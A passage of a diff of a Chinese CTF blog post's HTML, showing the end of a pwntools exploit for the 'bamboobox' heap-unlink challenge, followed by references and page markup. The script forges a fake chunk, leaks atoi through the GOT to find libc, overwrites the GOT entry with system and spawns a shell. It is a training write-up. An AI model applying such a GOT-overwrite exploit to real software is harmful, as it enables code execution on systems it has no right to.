class="keyword">import</span> sys</span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span></span><br><span class="line">context.log_level = <span class="string">&quot;debug&quot;</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># io = process(&quot;./bamboobox&quot;)</span></span><br><span class="line">io = remote(<span class="string">&#x27;node5.buuoj.cn&#x27;</span>, <span class="number">29958</span>)</span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./bamboobox&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">DEBUG</span>():</span><br><span class="line">    raw_input(<span class="string">&quot;DEBUG: &quot;</span>)</span><br><span class="line">    gdb.attach(io)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">show</span>():</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="string">b&quot;1&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">add</span>(<span class="params">length, name</span>):</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="string">b&quot;2&quot;</span>)</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="built_in">str</span>(length).encode())</span><br><span class="line">    io.sendafter(<span class="string">b&quot;:&quot;</span>, name)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">change</span>(<span class="params">idx, length, name</span>):</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="string">b&quot;3&quot;</span>)</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="built_in">str</span>(idx).encode())</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="built_in">str</span>(length).encode())</span><br><span class="line">    io.sendafter(<span class="string">b&quot;:&quot;</span>, name)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">remove</span>(<span class="params">idx</span>):</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="string">b&quot;4&quot;</span>)</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="built_in">str</span>(idx).encode())</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">exit</span>():</span><br><span class="line">    io.sendlineafter(<span class="string">b&quot;:&quot;</span>, <span class="string">b&quot;5&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    add(<span class="number">0x40</span>, <span class="string">b&#x27;0&#x27;</span> * <span class="number">8</span>)</span><br><span class="line">    add(<span class="number">0x80</span>, <span class="string">b&#x27;1&#x27;</span> * <span class="number">8</span>)</span><br><span class="line">    add(<span class="number">0x40</span>, <span class="string">b&#x27;2&#x27;</span> * <span class="number">8</span>)</span><br><span class="line">    ptr = <span class="number">0x6020c8</span></span><br><span class="line"></span><br><span class="line">    fakeChunk = flat([<span class="number">0</span>, <span class="number">0x41</span>, ptr - <span class="number">0x18</span>, ptr - <span class="number">0x10</span>, cyclic(<span class="number">0x20</span>), <span class="number">0x40</span>, <span class="number">0x90</span>])</span><br><span class="line">    change(<span class="number">0</span>, <span class="number">0x80</span>, fakeChunk)</span><br><span class="line">    remove(<span class="number">1</span>)</span><br><span class="line">    payload = flat([<span class="number">0</span>, <span class="number">0</span>, <span class="number">0x40</span>, elf.got[<span class="string">&#x27;atoi&#x27;</span>]])</span><br><span class="line">    change(<span class="number">0</span>, <span class="number">0x80</span>, payload)</span><br><span class="line">    show()</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 泄露atoi地址</span></span><br><span class="line">    atoi_addr = u64(io.recvuntil(<span class="string">b&quot;\x7f&quot;</span>)[-<span class="number">6</span>:].ljust(<span class="number">8</span>, <span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    success(<span class="string">&quot;atoi_addr -&gt; &#123;:#x&#125;&quot;</span>.<span class="built_in">format</span>(atoi_addr))</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 使用LibcSearcher查找libc版本</span></span><br><span class="line">    libc = LibcSearcher(<span class="string">&#x27;atoi&#x27;</span>, atoi_addr)</span><br><span class="line">    libc_base = atoi_addr - libc.dump(<span class="string">&#x27;atoi&#x27;</span>)</span><br><span class="line">    system_addr = libc_base + libc.dump(<span class="string">&#x27;system&#x27;</span>)</span><br><span class="line">    </span><br><span class="line">    success(<span class="string">&quot;libc_base -&gt; &#123;:#x&#125;&quot;</span>.<span class="built_in">format</span>(libc_base))</span><br><span class="line">    success(<span class="string">&quot;system_addr -&gt; &#123;:#x&#125;&quot;</span>.<span class="built_in">format</span>(system_addr))</span><br><span class="line">    </span><br><span class="line">    pause()</span><br><span class="line"></span><br><span class="line">    change(<span class="number">0</span>, <span class="number">0x8</span>, p64(system_addr))</span><br><span class="line">    io.sendline(<span class="string">b&#x27;$0&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    io.interactive()</span><br><span class="line">    io.close()</span><br></pre></td></tr></table></figure>
 
 
 
 <h2 id="References"><a href="#References" class="headerlink" title="References"></a>References</h2><ul>
 <li><p>CTF-Wiki</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://ctf-wiki.org/pwn/linux/user-mode/heap/ptmalloc2/unlink/#2014-hitcon-stkof">Unlink</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9jdGYtd2lraS5vcmcvcHduL2xpbnV4L3VzZXItbW9kZS9oZWFwL3B0bWFsbG9jMi91bmxpbmsvIzIwMTQtaGl0Y29uLXN0a29m">Unlink</span></li>
 </ul>
 </li>
 <li><p>CSDN</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://hollk.blog.csdn.net/article/details/108481889?spm=1001.2014.3001.5502">好好说话之unlink</a></li>
-<li><a target="_blank" rel="noopener" href="https://blog.csdn.net/fzucaicai/article/details/129705468">堆溢出——unlink漏洞攻击（bamboobox）</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9ob2xsay5ibG9nLmNzZG4ubmV0L2FydGljbGUvZGV0YWlscy8xMDg0ODE4ODk/c3BtPTEwMDEuMjAxNC4zMDAxLjU1MDI=">好好说话之unlink</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9ibG9nLmNzZG4ubmV0L2Z6dWNhaWNhaS9hcnRpY2xlL2RldGFpbHMvMTI5NzA1NDY4">堆溢出——unlink漏洞攻击（bamboobox）</span></li>
 </ul>
 </li>
 <li><p>博客园</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://www.cnblogs.com/lordtianqiyi/articles/16345374.html">堆漏洞之unlink &amp; 2014 HITCON stkof</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.cnblogs.com/nemuzuki/p/17286811.html">堆块chunk介绍&amp;堆溢出漏洞的unlink利用原理</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly93d3cuY25ibG9ncy5jb20vbG9yZHRpYW5xaXlpL2FydGljbGVzLzE2MzQ1Mzc0Lmh0bWw=">堆漏洞之unlink &amp; 2014 HITCON stkof</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly93d3cuY25ibG9ncy5jb20vbmVtdXp1a2kvcC8xNzI4NjgxMS5odG1s">堆块chunk介绍&amp;堆溢出漏洞的unlink利用原理</span></li>
 </ul>
 </li>
 <li><p>Blogs</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://iyheart.github.io/2024/10/11/CTFblog/PWN%E7%B3%BB%E5%88%97blog/Linux_pwn/2.%E5%A0%86%E7%B3%BB%E5%88%97/PWN%E5%A0%86unlink/">PWN堆unlink</a></li>
-<li><a target="_blank" rel="noopener" href="https://jimi-lab.github.io/2025/08/18/%E5%A0%86%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E6%89%8B%E6%B3%95/">堆溢出利用</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.nan0in27.cn/p/%E5%A0%86%E6%BA%A2%E5%87%BAunlink%E6%BC%8F%E6%B4%9E%E6%94%BB%E5%87%BBbuu%E4%B8%BE%E4%BE%8B/">堆溢出——unlink漏洞攻击（buu举例）</a></li>
-<li><a target="_blank" rel="noopener" href="https://zicai.github.io/wooyun_articles/drops/%E5%A0%86%E6%BA%A2%E5%87%BA%E7%9A%84unlink%E5%88%A9%E7%94%A8%E6%96%B9%E6%B3%95.html">堆溢出的unlink利用方法</a></li>
-<li><a target="_blank" rel="noopener" href="https://github.com/acama/acez.re/blob/main/CTF%20Writeup%20-%20HITCON%20CTF%202014%20stkof%20or%20the%20%22unexploitable%22%20heap%20overflow%20%3F.md">CTF Writeup - HITCON CTF 2014 stkof or the “unexploitable” heap overflow ?</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9peWhlYXJ0LmdpdGh1Yi5pby8yMDI0LzEwLzExL0NURmJsb2cvUFdOJUU3JUIzJUJCJUU1JTg4JTk3YmxvZy9MaW51eF9wd24vMi4lRTUlQTAlODYlRTclQjMlQkIlRTUlODglOTcvUFdOJUU1JUEwJTg2dW5saW5rLw==">PWN堆unlink</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9qaW1pLWxhYi5naXRodWIuaW8vMjAyNS8wOC8xOC8lRTUlQTAlODYlRTYlQkElQTIlRTUlODclQkElRTUlODglQTklRTclOTQlQTglRTYlODklOEIlRTYlQjMlOTUv">堆溢出利用</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly93d3cubmFuMGluMjcuY24vcC8lRTUlQTAlODYlRTYlQkElQTIlRTUlODclQkF1bmxpbmslRTYlQkMlOEYlRTYlQjQlOUUlRTYlOTQlQkIlRTUlODclQkJidXUlRTQlQjglQkUlRTQlQkUlOEIv">堆溢出——unlink漏洞攻击（buu举例）</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly96aWNhaS5naXRodWIuaW8vd29veXVuX2FydGljbGVzL2Ryb3BzLyVFNSVBMCU4NiVFNiVCQSVBMiVFNSU4NyVCQSVFNyU5QSU4NHVubGluayVFNSU4OCVBOSVFNyU5NCVBOCVFNiU5NiVCOSVFNiVCMyU5NS5odG1s">堆溢出的unlink利用方法</span></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2FjYW1hL2FjZXoucmUvYmxvYi9tYWluL0NURiUyMFdyaXRldXAlMjAtJTIwSElUQ09OJTIwQ1RGJTIwMjAxNCUyMHN0a29mJTIwb3IlMjB0aGUlMjAlMjJ1bmV4cGxvaXRhYmxlJTIyJTIwaGVhcCUyMG92ZXJmbG93JTIwJTNGLm1k">CTF Writeup - HITCON CTF 2014 stkof or the “unexploitable” heap overflow ?</span></li>
 </ul>
 </li>
 <li><p>先知</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://xz.aliyun.com/news/5361">堆入门—unlink的理解和各种题型总结</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly94ei5hbGl5dW4uY29tL25ld3MvNTM2MQ==">堆入门—unlink的理解和各种题型总结</span></li>
 </ul>
 </li>
 <li><p>看雪</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://bbs.kanxue.com/thread-289464.htm">堆学习：Unlink attack</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly9iYnMua2FueHVlLmNvbS90aHJlYWQtMjg5NDY0Lmh0bQ==">堆学习：Unlink attack</span></li>
 </ul>
 </li>
 <li><p>Bilibili</p>
 <ul>
-<li><a target="_blank" rel="noopener" href="https://www.bilibili.com/video/BV11q4y1E7E2?vd_source=03d433e8ec785208bc57517d4c340d73">【星盟安全】PWN系列教程 第20节 Unlink</a></li>
+<li><span class="exturl" data-url="aHR0cHM6Ly93d3cuYmlsaWJpbGkuY29tL3ZpZGVvL0JWMTFxNHkxRTdFMj92ZF9zb3VyY2U9MDNkNDMzZThlYzc4NTIwOGJjNTc1MTdkNGMzNDBkNzM=">【星盟安全】PWN系列教程 第20节 Unlink</span></li>
 </ul>
 </li>
 </ul>
 
-                
-              </div>
-            
-            <hr/>
-            <div>
-              <div class="post-metas my-3">
-  
-    <div class="post-meta mr-3 d-flex align-items-center">
-      <i class="iconfont icon-category"></i>
-      
-
-<span class="category-chains">
-  
-  
-    
-      <span class="category-chain">
-        
-  <a href="/categories/Heap/" class="category-chain-item">Heap</a>
-  
-  
-
-      </span>
-    
-  
-</span>
-
-    </div>
-  
-  
-    <div class="post-meta">
-      <i class="iconfont icon-tags"></i>
-      
-        <a href="/tags/Pwn/" class="print-no-link">#Pwn</a>
-      
-        <a href="/tags/%E5%A0%86/" class="print-no-link">#堆</a>
-      
-        <a href="/tags/unlink/" class="print-no-link">#unlink</a>
-      
-    </div>
-  
-</div>
-
-
-              
-  
-
-  <div class="license-box my-3">
-    <div class="license-title">
-      <div>Unlink Attack</div>
-      <div>https://zer0ptr.github.io/2026/02/11/heap-ptmalloc2-unlink/</div>
-    </div>
-    <div class="license-meta">
-      
-        <div class="license-meta-item">
-          <div>作者</div>
-          <div>zer0ptr</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>发布于</div>
-          <div>2026年2月11日</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>更新于</div>
-          <div>2026年5月30日</div>
-        </div>
-      
-      
-        <div class="license-meta-item">
-          <div>许可协议</div>
-          <div>
-            
-              
-              
-                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
-                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
-                    <i class="iconfont icon-cc-by"></i>
-                  </span>
-                </a>
-              
-            
-          </div>
-        </div>
-      
-    </div>
-    <div class="license-icon iconfont"></div>
+      <div class="tags">
+          <a href="/tags/Pwn/" rel="tag"><i class="ic i-tag"></i> Pwn</a>
+          <a href="/tags/%E5%A0%86/" rel="tag"><i class="ic i-tag"></i> 堆</a>
+          <a href="/tags/unlink/" rel="tag"><i class="ic i-tag"></i> unlink</a>
+      </div>
   </div>
 
+   <footer>
 
+    <div class="meta">
+  <span class="item">
+    <span class="icon">
+      <i class="ic i-calendar-check"></i>
+    </span>
+    <span class="text">更新于</span>
+    <time title="修改时间：2026-05-30 00:23:27" itemprop="dateModified" datetime="2026-05-30T00:23:27+08:00">2026-05-30</time>
+  </span>
+</div>
 
-              
-                <div class="post-prevnext my-3">
-                  <article class="post-prev col-6">
-                    
-                    
-                      <a href="/2026/02/20/use-after-free-learning/" title="Use After Free">
-                        <i class="iconfont icon-arrowleft"></i>
-                        <span class="hidden-mobile">Use After Free</span>
-                        <span class="visible-mobile">上一篇</span>
-                      </a>
-                    
-                  </article>
-                  <article class="post-next col-6">
-                    
-                    
-                      <a href="/2026/02/09/chunk-extend-overlapping/" title="Chunk Extend and Overlapping">
-                        <span class="hidden-mobile">Chunk Extend and Overlapping</span>
-                        <span class="visible-mobile">下一篇</span>
-                        <i class="iconfont icon-arrowright"></i>
-                      </a>
-                    
-                  </article>
-                </div>
-              
-            </div>
-
-            
-  
-  
-    <article id="comments" lazyload>
       
-    <div id="giscus" class="giscus"></div>
-    <script type="text/javascript">
-      Fluid.utils.loadComments('#giscus', function() {
-        var options = {"repo":"zer0ptr/zer0ptr.github.io","repo-id":"R_kgDOQ7_WQA","category":"Q&A","category-id":"DIC_kwDOQ7_WQM4C1Wz3","theme-light":"light","theme-dark":"dark","mapping":"pathname","reactions-enabled":1,"emit-metadata":0,"input-position":"top","lang":"zh-CN"};
-        var attributes = {};
-        for (let option in options) {
-          if (!option.startsWith('theme-')) {
-            var key = option.startsWith('data-') ? option : 'data-' + option;
-            attributes[key] = options[option];
-          }
-        }
-        var light = 'light';
-        var dark = 'dark';
-        window.GiscusThemeLight = light;
-        window.GiscusThemeDark = dark;
-        attributes['data-theme'] = document.documentElement.getAttribute('data-user-color-scheme') === 'dark' ? dark : light;
-        for (let attribute in attributes) {
-          var value = attributes[attribute];
-          if (value === undefined || value === null || value === '') {
-            delete attributes[attribute];
-          }
-        }
-        var s = document.createElement('script');
-        s.setAttribute('src', 'https://giscus.app/client.js');
-        s.setAttribute('crossorigin', 'anonymous');
-        for (let attribute in attributes) {
-          s.setAttribute(attribute, attributes[attribute]);
-        }
-        var ss = document.getElementsByTagName('script');
-        var e = ss.length > 0 ? ss[ss.length - 1] : document.head || document.documentElement;
-        e.parentNode.insertBefore(s, e.nextSibling);
-      });
-    </script>
-    <noscript>Please enable JavaScript to view the comments</noscript>
 
-
-    </article>
-  
-
-
-          </article>
-        </div>
-      </div>
-    </div>
-
-    <div class="side-col d-none d-lg-block col-lg-2">
-      
-  <aside class="sidebar" style="margin-left: -1rem">
-    <div id="toc">
-  <p class="toc-header">
-    <i class="iconfont icon-list"></i>
-    <span>目录</span>
-  </p>
-  <div class="toc-body" id="toc-body"></div>
+<div id="copyright">
+<ul>
+  <li class="author">
+    <strong>本文作者： </strong>Rainie <i class="ic i-at"><em>@</em></i>Rainie的碎碎念
+  </li>
+  <li class="link">
+    <strong>本文链接：</strong>
+    <a href="https://zer0ptr.github.io/2026/02/11/heap-ptmalloc2-unlink/" title="Unlink Attack">https://zer0ptr.github.io/2026/02/11/heap-ptmalloc2-unlink/</a>
+  </li>
+  <li class="license">
+    <strong>版权声明： </strong>本站所有文章除特别声明外，均采用 <span class="exturl" data-url="aHR0cHM6Ly9jcmVhdGl2ZWNvbW1vbnMub3JnL2xpY2Vuc2VzL2J5LW5jLXNhLzQuMC9kZWVkLnpo"><i class="ic i-creative-commons"><em>(CC)</em></i>BY-NC-SA</span> 许可协议。转载请注明出处！
+  </li>
+</ul>
 </div>
-
-
-
-  </aside>
-
-
-    </div>
-  </div>
-</div>
-
-
-
-
-
-  
-
-
-
-  
-
-
-
-  
-
-
-
-  
-
-
-
-  
-
-
-  
-  
-
-
-
-
-
-
-
-
-
-    
-
-    
-      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
-        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
-      </a>
-    
-
-    
-      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
-     aria-hidden="true">
-  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
-    <div class="modal-content">
-      <div class="modal-header text-center">
-        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
-        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
-          <span aria-hidden="true">&times;</span>
-        </button>
-      </div>
-      <div class="modal-body mx-3">
-        <div class="md-form mb-5">
-          <input type="text" id="local-search-input" class="form-control validate">
-          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
-        </div>
-        <div class="list-group" id="local-search-result"></div>
-      </div>
-    </div>
-  </div>
-</div>
-
-    
-
-    
-  </main>
-
-  <footer>
-    <div class="footer-inner">
-  
-    <div class="footer-content">
-       <br> <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> <br> <a href="https://icp.gov.moe/?keyword=20260320" target="_blank" rel="noopener nofollow">萌ICP备20260320号</a> <br> 
-    </div>
-  
-  
-    <div class="statistics">
-  
-  
-
-  
-    
-      <span id="busuanzi_container_site_pv" style="display: none">
-        总访问量 
-        <span id="busuanzi_value_site_pv"></span>
-         次
-      </span>
-    
-    
-      <span id="busuanzi_container_site_uv" style="display: none">
-        总访客数 
-        <span id="busuanzi_value_site_uv"></span>
-         人
-      </span>
-    
-    
-
-  
-
-</div>
-
-  
-  
-</div>
-
 
   </footer>
 
-  <!-- Scripts -->
+</article>
+
+  </div>
   
-  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
-  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
 
-  <script>
-    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
-    NProgress.start()
-    window.addEventListener('load', function() {
-      NProgress.done();
-    })
-  </script>
-
-
-<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
-<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
-<script  src="/js/events.js" ></script>
-<script  src="/js/plugins.js" ></script>
-
-
-  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
-  <script>
-    (function (window, document) {
-      var typing = Fluid.plugins.typing;
-      var subtitle = document.getElementById('subtitle');
-      if (!subtitle || !typing) {
-        return;
-      }
-      var text = subtitle.getAttribute('data-typed-text');
+<div class="post-nav">
+    <div class="item left">
       
-        typing(text);
+
+  <a href="/2026/02/09/chunk-extend-overlapping/" itemprop="url" rel="prev" data-background-image="&#x2F;images&#x2F;bg&#x2F;4.jpg" title="Chunk Extend and Overlapping">
+  <span class="type">上一篇</span>
+  <span class="category"><i class="ic i-flag"></i> Heap</span>
+  <h3>Chunk Extend and Overlapping</h3>
+  </a>
+
+    </div>
+    <div class="item right">
       
-    })(window, document);
-  </script>
 
+  <a href="/2026/02/20/use-after-free-learning/" itemprop="url" rel="next" data-background-image="&#x2F;images&#x2F;bg&#x2F;9.jpg" title="Use After Free">
+  <span class="type">下一篇</span>
+  <span class="category"><i class="ic i-flag"></i> Heap</span>
+  <h3>Use After Free</h3>
+  </a>
 
-
-
-  
-    <script  src="/js/img-lazyload.js" ></script>
-  
-
-
-
+    </div>
+</div>
 
   
-<script>
-  Fluid.utils.createScript('https://lib.baomitu.com/tocbot/4.20.1/tocbot.min.js', function() {
-    var toc = jQuery('#toc');
-    if (toc.length === 0 || !window.tocbot) { return; }
-    var boardCtn = jQuery('#board-ctn');
-    var boardTop = boardCtn.offset().top;
-
-    function isExpandAllEnabled() {
-      return CONFIG.toc && CONFIG.toc.expand_all === true;
-    }
-    function expandAllToc() {
-      if (!isExpandAllEnabled()) { return; }
-      jQuery('#toc-body .tocbot-is-collapsed').removeClass('tocbot-is-collapsed');
-    }
-    function updateTocToggle($li, $childList) {
-      var $toggle = $li.children('.toc-toggle');
-      if ($toggle.length === 0) { return; }
-      var collapsed = $childList.hasClass('tocbot-is-collapsed');
-      $toggle
-        .toggleClass('toc-toggle-collapsed', collapsed)
-        .toggleClass('toc-toggle-expanded', !collapsed);
-    }
-    function bindTocToggle() {
-      if (!isExpandAllEnabled()) { return; }
-      jQuery('#toc-body .toc-list-item').each(function() {
-        var $li = jQuery(this);
-        var $childList = $li.children('ol');
-        if ($childList.length === 0) {
-          if ($li.children('.toc-toggle').length === 0) {
-            $li.prepend('<span class="toc-toggle toc-toggle-placeholder" aria-hidden="true">›</span>');
-          }
-          return;
-        }
-
-        if ($li.children('.toc-toggle').length === 0) {
-          $li.prepend('<span class="toc-toggle toc-toggle-expanded" aria-hidden="true">›</span>');
-        }
-        updateTocToggle($li, $childList);
-      });
-      jQuery('#toc-body').off('click.tocToggle').on('click.tocToggle', '.toc-toggle', function(e) {
-        e.preventDefault();
-        e.stopPropagation();
-        var $li = jQuery(this).parent('.toc-list-item');
-        var $childList = $li.children('ol');
-        if ($childList.length === 0) { return; }
-        $childList.toggleClass('tocbot-is-collapsed');
-        updateTocToggle($li, $childList);
-      });
-      if (!window.__tocToggleObserver) {
-        window.__tocToggleObserver = new MutationObserver(function(mutations) {
-          mutations.forEach(function(mutation) {
-            if (mutation.type !== 'attributes' || mutation.attributeName !== 'class') { return; }
-            var $list = jQuery(mutation.target);
-            var $li = $list.parent('.toc-list-item');
-            if ($li.length === 0) { return; }
-            updateTocToggle($li, $list);
-          });
-        });
-        jQuery('#toc-body ol').each(function() {
-          window.__tocToggleObserver.observe(this, { attributes: true });
-        });
-      }
-    }
-    var tocConfig = Object.assign({
-      tocSelector     : '#toc-body',
-      contentSelector : '.markdown-body',
-      linkClass       : 'tocbot-link',
-      activeLinkClass : 'tocbot-active-link',
-      listClass       : 'tocbot-list',
-      isCollapsedClass: 'tocbot-is-collapsed',
-      collapsibleClass: 'tocbot-is-collapsible',
-      scrollSmooth    : true,
-      includeTitleTags: true,
-      headingsOffset  : -boardTop,
-    }, CONFIG.toc);
-    if (isExpandAllEnabled()) {
-      tocConfig.collapseDepth = 6;
-    }
-    window.tocbot.init(tocConfig);
-    if (toc.find('.toc-list-item').length > 0) {
-      toc.css('visibility', 'visible');
-    }
-    expandAllToc();
-    bindTocToggle();
-
-    Fluid.events.registerRefreshCallback(function() {
-      if ('tocbot' in window) {
-        tocbot.refresh();
-        var toc = jQuery('#toc');
-        if (toc.length === 0 || !tocbot) {
-          return;
-        }
-        if (toc.find('.toc-list-item').length > 0) {
-          toc.css('visibility', 'visible');
-        }
-        expandAllToc();
-        bindTocToggle();
-      }
-    });
-  });
-</script>
+  <div class="wrap" id="comments"></div>
 
 
-  <script src=https://lib.baomitu.com/clipboard.js/2.0.11/clipboard.min.js></script>
+        </div>
+        <div id="sidebar">
+          
 
-  <script>Fluid.plugins.codeWidget();</script>
+<div class="inner">
 
+  <div class="panels">
+    <div class="inner">
+      <div class="contents panel pjax" data-title="文章目录">
+          <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Overview"><span class="toc-number">1.</span> <span class="toc-text">Overview</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%BA%90%E7%A0%81%E8%A7%A3%E8%AF%BB"><span class="toc-number">1.1.</span> <span class="toc-text">源码解读</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#unlink%E7%9A%84%E7%BB%95%E8%BF%87%E5%92%8C%E5%88%A9%E7%94%A8"><span class="toc-number">2.</span> <span class="toc-text">unlink的绕过和利用</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%BB%95%E8%BF%87%E6%8A%80%E5%B7%A7"><span class="toc-number">2.1.</span> <span class="toc-text">绕过技巧</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#2014-HITCON-stkof"><span class="toc-number">3.</span> <span class="toc-text">2014 HITCON stkof</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#HITCON-Training-Lab-Unlink"><span class="toc-number">4.</span> <span class="toc-text">HITCON Training Lab - Unlink</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Checksec"><span class="toc-number">4.1.</span> <span class="toc-text">Checksec</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%88%86%E6%9E%90"><span class="toc-number">4.2.</span> <span class="toc-text">分析</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#main%E5%87%BD%E6%95%B0"><span class="toc-number">4.2.1.</span> <span class="toc-text">main函数</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#EXP"><span class="toc-number">4.2.2.</span> <span class="toc-text">EXP</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#References"><span class="toc-number">5.</span> <span class="toc-text">References</span></a></li></ol>
+      </div>
+      <div class="related panel pjax" data-title="系列文章">
+        <ul>
+          <li><a href="/2026/02/06/heap_glibc_malloc_chunk/" rel="bookmark" title="glibc_malloc_chunk,bin,threading,arena,system_call">glibc_malloc_chunk,bin,threading,arena,system_call</a></li><li><a href="/2026/02/07/offbyone/" rel="bookmark" title="Linux Heap PWN：offbyone">Linux Heap PWN：offbyone</a></li><li><a href="/2026/02/09/chunk-extend-overlapping/" rel="bookmark" title="Chunk Extend and Overlapping">Chunk Extend and Overlapping</a></li><li class="active"><a href="/2026/02/11/heap-ptmalloc2-unlink/" rel="bookmark" title="Unlink Attack">Unlink Attack</a></li><li><a href="/2026/02/20/use-after-free-learning/" rel="bookmark" title="Use After Free">Use After Free</a></li><li><a href="/2026/03/29/fastbin-attack/" rel="bookmark" title="Fast Bin Attack">Fast Bin Attack</a></li><li><a href="/2026/04/06/unsortedbin-attack/" rel="bookmark" title="Linux Heap PWN：Unsorted Bin Attack">Linux Heap PWN：Unsorted Bin Attack</a></li><li><a href="/2026/04/06/largebin-attack/" rel="bookmark" title="Linux Heap PWN：Large Bin Attack">Linux Heap PWN：Large Bin Attack</a></li>
+        </ul>
+      </div>
+      <div class="overview panel" data-title="站点概览">
+        <div class="author" itemprop="author" itemscope itemtype="http://schema.org/Person">
+  <img class="image" itemprop="image" alt="Rainie"
+      data-src="/images/avatar.jpg">
+  <p class="name" itemprop="name">Rainie</p>
+  <div class="description" itemprop="description"></div>
+</div>
 
+<nav class="state">
+    <div class="item posts">
+      <a href="/archives/">
+        <span class="count">30</span>
+        <span class="name">文章</span>
+      </a>
+    </div>
+    <div class="item categories">
+      <a href="/categories/">
+        <span class="count">9</span>
+        <span class="name">分类</span>
+      </a>
+    </div>
+    <div class="item tags">
+      <a href="/tags/">
+        <span class="count">51</span>
+        <span class="name">标签</span>
+      </a>
+    </div>
+</nav>
+
+<div class="social">
+      <span class="exturl item github" data-url="aHR0cHM6Ly9naXRodWIuY29tL3plcjBwdHI=" title="https:&#x2F;&#x2F;github.com&#x2F;zer0ptr"><i class="ic i-github"></i></span>
+      <span class="exturl item twitter" data-url="aHR0cHM6Ly90d2l0dGVyLmNvbS96ZXIwcHRy" title="https:&#x2F;&#x2F;twitter.com&#x2F;zer0ptr"><i class="ic i-twitter"></i></span>
+      <span class="exturl item zhihu" data-url="aHR0cHM6Ly93d3cuemhpaHUuY29tL3Blb3BsZS9yYWluaWV6aGVuZw==" title="https:&#x2F;&#x2F;www.zhihu.com&#x2F;people&#x2F;rainiezheng"><i class="ic i-zhihu"></i></span>
